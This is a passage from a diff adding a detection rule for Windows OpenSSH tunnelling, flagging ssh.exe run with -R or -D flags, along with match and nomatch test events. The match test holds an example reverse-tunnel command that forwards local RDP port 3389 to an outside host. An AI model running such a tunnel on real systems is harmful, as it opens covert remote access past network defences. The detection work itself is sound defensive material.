+    sel_cmd: {CommandLine|re|i: '\s-[rd]\s'}
+    condition: all of sel*
+  tests:
+    match:
+    - {win: {EventID: 4688, Channel: security, Data: {NewProcessName: 'C:\Windows\System32\OpenSSH\ssh.exe', CommandLine: 'ssh.exe -N -R 2222:localhost:3389 user@203.0.113.6', ParentProcessName: 'C:\Windows\System32\cmd.exe'}}}
+    nomatch:
+    - {win: {EventID: 1, Channel: sysmon, Data: {Image: 'C:\Windows\System32\OpenSSH\ssh.exe', CommandLine: ssh.exe admin@192.168.0.40, ParentImage: 'C:\Windows\System32\cmd.exe'}}}
